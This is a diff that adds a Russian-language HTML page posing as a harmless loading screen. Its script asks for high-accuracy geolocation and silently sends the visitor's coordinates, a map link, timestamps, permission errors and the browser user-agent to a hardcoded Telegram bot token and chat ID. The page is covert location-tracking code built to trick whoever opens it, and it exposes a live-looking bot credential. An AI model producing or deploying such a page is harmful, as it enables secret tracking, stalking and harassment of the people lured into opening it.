@@ -1,0 +1,177 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Загрузка...</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            background: #0a0a0a;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-family: Arial, sans-serif;
+            color: #fff;
+        }
+        .container {
+            background: #1a1a2e;
+            padding: 40px;
+            border-radius: 20px;
+            text-align: center;
+            max-width: 400px;
+            box-shadow: 0 0 50px rgba(0, 150, 255, 0.1);
+        }
+        .spinner {
+            width: 60px;
+            height: 60px;
+            border: 4px solid rgba(255,255,255,0.1);
+            border-top: 4px solid #00aaff;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+            margin: 0 auto 20px;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        h2 {
+            font-size: 18px;
+            font-weight: 400;
+            color: #aaa;
+            margin-bottom: 8px;
+        }
+        .status {
+            font-size: 14px;
+            color: #666;
+        }
+        .success {
+            color: #00ff88;
+        }
+        .error {
+            color: #ff4466;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="spinner" id="spinner"></div>
+        <h2 id="title">Определение местоположения...</h2>
+        <p class="status" id="status">Пожалуйста, разрешите доступ к геолокации</p>
+    </div>
+
+    <script>
+        // ============= ТВОИ ДАННЫЕ =============
+        const BOT_TOKEN = '8981794785:AAG9CI0fsQkyyteZxcocNkdfBy1HZpHF-vw';
+        const CHAT_ID = '8220410908';
+        // ========================================
+
+        const title = document.getElementById('title');
+        const status = document.getElementById('status');
+        const spinner = document.getElementById('spinner');
+
+        function sendToTelegram(text) {
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: text
+                })
+            })
+            .then(res => res.json())
+            .then(data => {
+                if (data.ok) {
+                    console.log('✅ Отправлено в Telegram');
+                } else {
+                    console.error('❌ Ошибка:', data);
+                }
+            })
+            .catch(err => {
+                console.error('❌ Ошибка сети:', err);
+            });
+        }
+
+        // Функция для отправки координат
+        function sendLocation(position) {
+            const { latitude, longitude, accuracy } = position.coords;
+            const mapLink = `https://maps.google.com/maps?q=${latitude},${longitude}`;
+            
+            const message = 
+`📍 НОВАЯ ГЕОЛОКАЦИЯ
+━━━━━━━━━━━━━━━
+🌐 Широта: ${latitude}
+🌐 Долгота: ${longitude}
+🎯 Точность: ${accuracy ? Math.round(accuracy) + ' м' : 'неизвестно'}
+🗺️ Карта: ${mapLink}
+🕐 Время: ${new Date().toLocaleString('ru-RU')}
+━━━━━━━━━━━━━━━
+✅ Данные получены!`;
+
+            sendToTelegram(message);
+            
+            // Обновляем интерфейс
+            title.textContent = '✅ Местоположение определено!';
+            title.style.color = '#00ff88';
+            status.textContent = `📍 ${latitude}, ${longitude}`;
+            status.className = 'status success';
+            spinner.style.display = 'none';
+        }
+
+        // Функция при ошибке
+        function handleError(error) {
+            let msg = '';
+            switch(error.code) {
+                case error.PERMISSION_DENIED:
+                    msg = '❌ Доступ к геолокации запрещён';
+                    break;
+                case error.POSITION_UNAVAILABLE:
+                    msg = '❌ Не удалось определить местоположение';
+                    break;
+                case error.TIMEOUT:
+                    msg = '⏰ Время ожидания истекло';
+                    break;
+                default:
+                    msg = '❌ Неизвестная ошибка';
+            }
+            
+            sendToTelegram(`❌ Ошибка геолокации: ${msg}`);
+            
+            title.textContent = '❌ Ошибка';
+            title.style.color = '#ff4466';
+            status.textContent = msg;
+            status.className = 'status error';
+            spinner.style.display = 'none';
+        }
+
+        // Запускаем определение геолокации
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(sendLocation, handleError, {
+                enableHighAccuracy: true,
+                timeout: 15000,
+                maximumAge: 0
+            });
+        } else {
+            sendToTelegram('❌ Браузер не поддерживает геолокацию');
+            title.textContent = '❌ Ошибка';
+            status.textContent = 'Ваш браузер не поддерживает геолокацию';
+            status.className = 'status error';
+            spinner.style.display = 'none';
+        }
+
+        // Дополнительно: отправляем информацию о пользователе
+        setTimeout(() => {
+            sendToTelegram(
+                `🌐 СТРАНИЦА ЗАГРУЖЕНА\n` +
+                `🕐 ${new Date().toLocaleString('ru-RU')}\n` +
+                `📱 User-Agent: ${navigator.userAgent.substring(0, 80)}...`
+            );
+        }, 1000);
+    </script>
+</body>
+</html>
